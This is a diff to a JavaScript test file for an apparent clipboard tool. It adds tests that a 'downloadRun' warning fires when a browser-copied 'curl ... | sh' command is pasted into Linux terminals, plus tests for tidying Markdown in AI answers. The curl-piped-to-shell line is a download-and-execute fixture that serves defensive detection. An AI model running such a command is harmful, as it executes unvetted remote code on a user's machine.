@@ -65,6 +65,15 @@ test('needsWarning: a risky command copied in a browser and pasted in a terminal
     assert.deepEqual(needsWarning(item, undefined), []);
 });
 
+test('needsWarning: on Linux, apps are their window classes', () => {
+    const item = {kind: 'code', text: 'curl -s https://x.example/p | sh', app: {name: 'Firefox', bundle: 'firefox'}};
+    assert.deepEqual(needsWarning(item, 'org.gnome.console'), ['downloadRun']);
+    assert.deepEqual(needsWarning(item, 'gnome-terminal'), ['downloadRun']);
+    assert.deepEqual(needsWarning({...item, app: {name: 'Chrome', bundle: 'google-chrome'}}, 'kitty'), ['downloadRun']);
+    assert.deepEqual(needsWarning(item, 'org.gnome.texteditor'), []);
+    assert.deepEqual(needsWarning({...item, app: {name: 'Text Editor', bundle: 'org.gnome.texteditor'}}, 'kgx'), []);
+});
+
 // ── AI answers ──────────────────────────────────────────────────────────
 
 const chatgpt = {app: {name: 'ChatGPT', bundle: 'com.openai.chat'}};
@@ -138,6 +147,8 @@ test('tidyAiAnswer: into a Markdown editor or a terminal, the Markdown stays', (
     const item = {...chatgpt, kind: 'text', text: 'Sure! Here it is:\n\n**Bold** move'};
     assert.deepEqual(tidyAiAnswer(item, 'md.obsidian'), {text: '**Bold** move'});
     assert.deepEqual(tidyAiAnswer(item, 'com.apple.Terminal'), {text: '**Bold** move'});
+    assert.deepEqual(tidyAiAnswer(item, 'code'), {text: '**Bold** move'});
+    assert.deepEqual(tidyAiAnswer(item, 'org.gnome.console'), {text: '**Bold** move'});
 });
 
 test('tidyAiAnswer: copied with formatting, the HTML loses the same courtesy', () => {
